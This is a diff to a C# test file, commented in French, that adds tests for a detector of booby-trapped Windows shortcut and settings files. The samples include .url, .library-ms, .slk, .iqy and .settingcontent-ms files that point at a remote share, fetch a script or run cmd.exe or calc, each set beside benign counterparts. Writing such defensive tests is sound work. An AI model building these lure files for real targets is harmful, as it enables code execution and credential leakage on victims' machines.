@@ -99,6 +99,8 @@ internal static class ImpactTests
         truth("Bureau à distance : serveur du bureau", ToolAbuse.DesktopTrap("full address:s:192.168.1.20\r\ndrivestoredirect:s:*") is null && ToolAbuse.DesktopTrap("full address:s:compta01") is null &&
             ToolAbuse.DesktopTrap(null) is null, "aucune remarque");
 
+        Lures(truth);
+
         // Commande interminable, faite pour essouffler l'analyse : elle ne doit pas retenir le lancement plus longtemps que sa patience.
         long slowest = 0;
         string worst = "";
@@ -122,5 +124,33 @@ internal static class ImpactTests
             [{ Site: "www.virustotal.com", Security: true }, { Site: "www.paypal.com", Security: false }], "deux lignes");
         truth("Annuaire de Windows : usages ordinaires laissés tranquilles", HostsGuard.Hijacks("127.0.0.1 monprojet.test\n192.168.1.5 nas.local\n0.0.0.0 ads.exemple.com\n0.0.0.0 www.facebook.com\n" +
             "0.0.0.0 vortex.data.microsoft.com\n203.0.113.9 preprod.exemple.com\n203.0.113.9 notgoogle.com").Count == 0, "aucune remarque");
+    }
+
+    /// <summary>Petits fichiers de réglage envoyés à la place d'un programme : pièges relevés, fichiers ordinaires laissés tranquilles.</summary>
+    private static void Lures(Action<string, bool, string> truth)
+    {
+        const string far = "203.0.113.9";
+        string share = S(@"\\", far, @"@80\da", "ta\\"), ns = "xmlns=\"http://schemas.microsoft.com/windows/2009/library\"";
+        int Score(string ext, string text) => LureFile.Examine(text, ext, out _).Select(f => f.Score).DefaultIfEmpty(0).Max();
+        string Library(string place) => $"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\r\n<libraryDescription {ns}><searchConnectorDescriptionList><searchConnectorDescription>" +
+            $"<simpleLocation><url>{place}</url></simpleLocation></searchConnectorDescription></searchConnectorDescriptionList></libraryDescription>";
+
+        truth("Raccourci Internet : fichier d'une adresse sans nom", Score(".url", S("[InternetShortcut]\r\nURL=fi", "le://", far, "/pub/facture.js")) >= 80, "refusé");
+        truth("Raccourci Internet : programme de Windows dans un dossier distant", Score(".url", S("[InternetShortcut]\r\nURL=C:\\Windows\\System32\\calc.exe\r\nWorking", "Directory=", share)) >= 80, "refusé");
+        truth("Raccourci Internet : icône distante", Score(".url", S("[InternetShortcut]\r\nURL=https://exemple.invalid/\r\nIcon", "File=", share, "a.ico")) is >= 50 and < 80, "signalé");
+        truth("Raccourci Internet : site, jeu et serveur du bureau", Score(".url", "[InternetShortcut]\r\nURL=https://exemple.invalid/a?b=c@80/d\r\nIconFile=C:\\Jeux\\a.ico") == 0 &&
+            Score(".url", "[InternetShortcut]\r\nURL=steam://rungameid/10") == 0 && Score(".url", "[InternetShortcut]\r\nURL=file://serveur/partage/notice.pdf") == 0 &&
+            Score(".url", "[InternetShortcut]\r\nURL=file:///C:/Users/Bob/notice.pdf\r\nIconFile=\\\\192.168.1.20\\partage\\a.ico") == 0, "aucune remarque");
+        truth("Bibliothèque : dossier d'un site", Score(".library-ms", Library(share)) >= 80 && Score(".searchconnector-ms", Library(@"\\exemple.invalid\doc")) is >= 50 and < 80, "relevée");
+        truth("Bibliothèque : dossiers de Windows et du bureau", Score(".library-ms", Library("knownfolder:{FDD39AD0-238F-46AF-ADB4-6C85480369C7}")) == 0 && Score(".library-ms", Library(@"\\nas\photos")) == 0 &&
+            Score(".library-ms", "<pas du xml") == 0, "aucune remarque");
+        truth("Thème : image distante", Score(".theme", S("[Control Panel\\Desktop]\r\nWall", "paper=", share, "a.jpg")) is >= 50 and < 80, "signalé");
+        truth("Thème : ordinaire", Score(".theme", "[Control Panel\\Desktop]\r\nWallpaper=%SystemRoot%\\web\\wallpaper\\Windows\\img0.jpg") == 0, "aucune remarque");
+        truth("Tableau d'un vieux format : commande", Score(".slk", S("ID;P\nO;E\nC;X1;Y1;K0;EEX", "EC(\"calc\")\nE")) >= 80 && Score(".slk", "ID;PWXL;N;E\nC;Y1;X1;K\"Total\"\nC;Y2;X1;K12;ESUM(R1C1)\nE") == 0, "refusée, tableau ordinaire laissé");
+        truth("Requête Excel : adresse sans nom", Score(".iqy", S("WEB\n1\nhtt", "p://", far, "/a")) >= 80 && Score(".iqy", "WEB\n1\nhttps://exemple.invalid/cours") < 50, "refusée, site nommé noté");
+        truth("Installation depuis une adresse sans nom", Score(".appinstaller", S("<AppInstaller Uri=\"htt", "p://", far, "/a.appinstaller\"/>")) is >= 50 and < 80 &&
+            Score(".appinstaller", "<AppInstaller Uri=\"https://exemple.invalid/a.appinstaller\"/>") == 0, "signalée, site nommé laissé");
+        truth("Faux réglage de Windows", Score(".settingcontent-ms", S("<PCSettings><SearchableContent><ApplicationInformation><Deep", "Link>%windir%\\system32\\cmd.exe /c calc</Deep", "Link></ApplicationInformation></SearchableContent></PCSettings>")) >= 80 &&
+            Score(".settingcontent-ms", "<PCSettings><SearchableContent><ApplicationInformation><DeepLink>%windir%\\system32\\control.exe</DeepLink></ApplicationInformation></SearchableContent></PCSettings>") == 0, "refusé, vrai réglage laissé");
     }
 }
